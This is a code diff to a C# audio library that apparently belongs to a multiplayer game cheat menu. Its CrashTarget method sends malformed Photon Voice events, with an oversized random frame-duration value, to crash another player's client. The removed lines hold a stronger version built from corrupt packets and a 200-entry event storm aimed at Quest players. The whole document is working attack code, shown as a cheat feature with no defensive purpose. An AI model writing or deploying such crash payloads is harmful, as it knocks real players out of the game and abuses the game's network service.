@@ -91,8 +91,8 @@ namespace iiMenu.Libraries.Audio
         }
 
         private static float lastVoiceCrash;
-
         // Thanks 1564244116798447688/Muck/zackxbt.gov for help with finding
+
         public static void CrashTarget(object target, int rigViewId)
         {
             if (Time.time - lastVoiceCrash < 0.5f)
@@ -126,21 +126,9 @@ namespace iiMenu.Libraries.Audio
             Dictionary<byte, object> voiceData = new Dictionary<byte, object>
             {
                 { 1, (byte)0 },         // vid
-                { 2, 48000 },           // sr
+                { 2, 24000 },           // sr
                 { 3, 2 },               // c
-                { 4, int.MaxValue },    // fd
-                { 5, 30000 },           // br
-                { 10, rigViewId },      // ud
-                { 11, (byte)0 },        // ev
-                { 12, Codec.AudioOpus } // c
-            };
-
-            Dictionary<byte, object> questKiller = new Dictionary<byte, object>
-            {
-                { 1, (byte)1 },         // vid
-                { 2, 24000 },          // sr - valid, so the decoder opens cleanly
-                { 3, 1 },               // c
-                { 4, 10000 },          // fd - small so main thread allocations stay sane
+                { 4, UnityEngine.Random.Range(1000000,24000000) },    // fd
                 { 5, 30000 },           // br
                 { 10, rigViewId },      // ud
                 { 11, (byte)0 },        // ev
@@ -151,7 +139,7 @@ namespace iiMenu.Libraries.Audio
             {
                 (byte)0,
                 (byte)1,
-                new object[] { voiceData, questKiller }
+                new object[] { voiceData }
             };
 
             ManagerRegistry.PhotonVoiceNetwork.Client.OpRaiseEvent(
@@ -160,57 +148,6 @@ namespace iiMenu.Libraries.Audio
                 raiseOptions,
                 sendOptions
             );
-
-            byte[] corruptPacket = new byte[3];
-            corruptPacket[0] = 0xFF;
-            corruptPacket[1] = 0x7F;
-            corruptPacket[2] = 0x00;
-
-            for (byte evNumber = 1; evNumber <= 2; evNumber++)
-            {
-                ManagerRegistry.PhotonVoiceNetwork.Client.OpRaiseEvent(
-                    Photon.Voice.VoiceEvent.Code,
-                    new object[] { (byte)1, evNumber, corruptPacket, (byte)0 },
-                    raiseOptions,
-                    sendOptions
-                );
-            }
-
-            object[] storm = new object[200];
-            for (int i = 0; i < storm.Length; i++)
-            {
-                storm[i] = new Dictionary<byte, object>
-                {
-                    { 1, (byte)(50 + i) }, // vid - fresh slots 50-249
-                    { 2, 24000 },          // sr
-                    { 3, 1 },              // c
-                    { 4, 10000 },          // fd
-                    { 5, 30000 },          // br
-                    { 10, rigViewId },     // ud
-                    { 11, (byte)0 },       // ev
-                    { 12, Codec.AudioOpus} // c
-                };
-            }
-
-            ManagerRegistry.PhotonVoiceNetwork.Client.OpRaiseEvent(
-                Photon.Voice.VoiceEvent.Code,
-                new object[] { (byte)0, (byte)1, storm },
-                raiseOptions,
-                sendOptions
-            );
-
-            for (byte evNumber = 1; evNumber <= 2; evNumber++)
-            {
-                for (int i = 0; i < storm.Length; i++)
-                {
-                    ManagerRegistry.PhotonVoiceNetwork.Client.OpRaiseEvent(
-                        Photon.Voice.VoiceEvent.Code,
-                        new object[] { (byte)(50 + i), evNumber, corruptPacket, (byte)0 },
-                        raiseOptions,
-                        sendOptions
-                    );
-                }
-            }
         }
 
         // Detected
